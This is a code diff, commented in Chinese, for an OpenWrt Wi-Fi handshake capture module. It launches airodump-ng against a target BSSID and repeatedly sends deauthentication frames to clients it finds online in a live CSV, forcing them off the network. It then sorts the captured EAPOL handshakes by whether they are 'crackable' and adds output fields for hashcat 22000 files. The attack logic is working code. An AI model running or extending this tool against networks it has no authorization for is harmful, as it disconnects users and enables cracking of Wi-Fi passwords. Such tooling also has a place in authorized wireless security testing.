@@ -10,7 +10,8 @@ from modules.capture_services.openwrt.command_builder import (
     normalize_channel,
     quote_argument,
 )
-from modules.capture_services.openwrt.result_converter import scan_eapol_presence
+from modules.capture_services.openwrt.result_converter import analyze_handshake_cap
+from modules.capture_services.openwrt.wifi_scanner import OpenWrtWifiScanner
 from modules.capture_services.openwrt.wireless_diagnostics import (
     collect_tool_failure_diagnostics,
 )
@@ -23,24 +24,38 @@ _DEAUTH_MAX_CLIENTS = 8
 
 @dataclass(frozen=True)
 class HandshakeCaptureResult:
-    """H 任务保留的原始 CAP 产物；文件存在不代表已经包含有效握手。
+    """H 任务保留的原始 CAP 产物。
 
-    has_eapol 是本地 EAPOL 存在性初筛结论：True 发现 EAPOL、False 确认没有、
-    None 无法判断；是否为完整握手仍由后续转换器确认。
+    verdict 是本地 EAPOL 结构分析结论：complete/m1m2/pmkid（可跑包）、partial
+    （零散 EAPOL）、none（确认没有）、unknown（无法判断）；verdict_detail 是一句
+    话说明。结构匹配不验证 MIC，最终以跑包为准。deauth_rounds 是本次发送去认证
+    的轮数（未开启为 0）。hc22000_path 是已生成的 22000 文件（未生成为空），
+    hc22000_note 说明未生成原因。
     """
 
     cap_path: str
     bssid: str
     ssid: str
-    has_eapol: bool | None = None
+    verdict: str = "unknown"
+    verdict_detail: str = ""
+    deauth_rounds: int = 0
+    hc22000_path: str = ""
+    hc22000_note: str = ""
 
 
 @dataclass(frozen=True)
 class HandshakeCaptureUpdate:
-    """H worker 发给主线程的有限时长进度，不直接修改页面。"""
+    """H worker 发给主线程的有限时长进度，不直接修改页面。
+
+    多目标批量任务附加 target_label/index/total/round_no；单目标沿用默认值。
+    """
 
     elapsed: int
     total: int
+    target_label: str = ""
+    target_index: int = 0
+    target_total: int = 0
+    round_no: int = 1
 
 
 class OpenWrtHandshakeCapture:
@@ -61,6 +76,7 @@ class OpenWrtHandshakeCapture:
         cancel_event=None,
         progress_callback=None,
         active_deauth=False,
+        file_tag="",
     ):
         """采集单个目标的原始 CAP，默认被动等待。
 
@@ -77,12 +93,16 @@ class OpenWrtHandshakeCapture:
         channel = normalize_channel(target.channel)
         duration = max(5, min(int(seconds), 3600))
         client_macs = self._ordered_client_macs(target)
-        prefix = PurePosixPath(workspace.remote_dir) / "handshake"
+        tag = "".join(char for char in str(file_tag) if char.isalnum())[:8]
+        prefix = PurePosixPath(workspace.remote_dir) / (f"handshake-{tag}" if tag else "handshake")
         remote_cap = PurePosixPath(f"{prefix}-01.cap")
+        # 同时写 CSV：扫描快照几分钟就过期（手机休眠/漫游），去认证必须打当前
+        # 在线的设备；每轮去认证前现读这份 CSV 刷新名单，读不到就沿用旧名单。
+        remote_csv = PurePosixPath(f"{prefix}-01.csv")
         command = (
             "airodump-ng "
             f"--bssid {quote_argument(bssid)} --channel {channel} "
-            "--write-interval 1 --output-format pcap "
+            "--write-interval 1 --output-format pcap,csv "
             f"--write {quote_argument(str(prefix))} {quote_argument(monitor_interface)}"
         )
         handle = self.process_manager.start(
@@ -98,7 +118,10 @@ class OpenWrtHandshakeCapture:
             started = time.monotonic()
             deadline = started + duration
             last_second = -1
-            next_deauth = started + _DEAUTH_INTERVAL if active_deauth and client_macs else None
+            # 开关打开就每轮都尝试：初始名单可能为空（扫描时无客户端），但中途
+            # 可能有设备上线，现读 CSV 后再决定打谁；全程无客户端则自然空转。
+            next_deauth = started + _DEAUTH_INTERVAL if active_deauth else None
+            deauth_rounds = 0
             while time.monotonic() < deadline:
                 if cancel_event is not None and cancel_event.is_set():
                     raise RuntimeError("定向握手抓包已取消。")
@@ -118,9 +141,17 @@ class OpenWrtHandshakeCapture:
                     )
                 now = time.monotonic()
                 if next_deauth is not None and now >= next_deauth:
-                    self._deauth_clients(
+                    live = self._refresh_live_clients(
+                        workspace, workspace_manager, remote_csv, tag, bssid, cancel_event
+                    )
+                    if live:
+                        client_macs = live
+                    sent = self._deauth_clients(
                         bssid, client_macs, monitor_interface, cancel_event
                     )
+                    # 只统计真正发出过帧的轮数，空转（无在线客户端）不计入。
+                    if sent:
+                        deauth_rounds += 1
                     next_deauth = now + _DEAUTH_INTERVAL
                 elapsed = min(duration, int(time.monotonic() - started))
                 if progress_callback is not None and elapsed != last_second:
@@ -147,15 +178,18 @@ class OpenWrtHandshakeCapture:
             raise RuntimeError(
                 "定向抓包没有生成原始 CAP，请确认目标仍在当前信道并检查无线驱动。"
             )
-        local_cap = workspace.local_dir / "handshake.cap"
+        local_cap = workspace.local_dir / (f"handshake-{tag}.cap" if tag else "handshake.cap")
         workspace_manager.download_atomic(remote_cap, local_cap)
         if progress_callback is not None:
             progress_callback(HandshakeCaptureUpdate(duration, duration))
+        analysis, _pairs = analyze_handshake_cap(local_cap, bssid)
         return HandshakeCaptureResult(
             str(local_cap),
             bssid,
             str(target.ssid or ""),
-            scan_eapol_presence(local_cap),
+            analysis.status,
+            analysis.detail,
+            deauth_rounds,
         )
 
     def _verify_tuned_channel(self, handle, monitor_interface, channel, cancel_event):
@@ -218,6 +252,31 @@ class OpenWrtHandshakeCapture:
             if len(seen) >= _DEAUTH_MAX_CLIENTS:
                 break
         return seen
+
+    def _refresh_live_clients(
+        self, workspace, workspace_manager, remote_csv, tag, bssid, cancel_event
+    ):
+        """从远端现抓 CSV 读取当前在线客户端，失败返回空元组。
+
+        调用方拿到非空才替换旧名单；同步失败、解析失败或目标无客户端时沿用
+        旧名单，绝不因此中断抓包。临时 CSV 留在会话目录，成功自动清理。
+        """
+
+        if cancel_event is not None and cancel_event.is_set():
+            return ()
+        local_csv = workspace.local_dir / (f"handshake-{tag}-live.csv" if tag else "handshake-live.csv")
+        try:
+            workspace_manager.download_atomic(remote_csv, local_csv)
+        except Exception:
+            return ()
+        try:
+            points = OpenWrtWifiScanner.parse_csv(local_csv, "")
+        except Exception:
+            return ()
+        for point in points:
+            if point.bssid.upper() == bssid.upper():
+                return self._ordered_client_macs(point)
+        return ()
 
     def _deauth_clients(self, bssid, client_macs, monitor_interface, cancel_event):
         """对给定客户端逐个发送定点去认证小包，返回成功轮数。
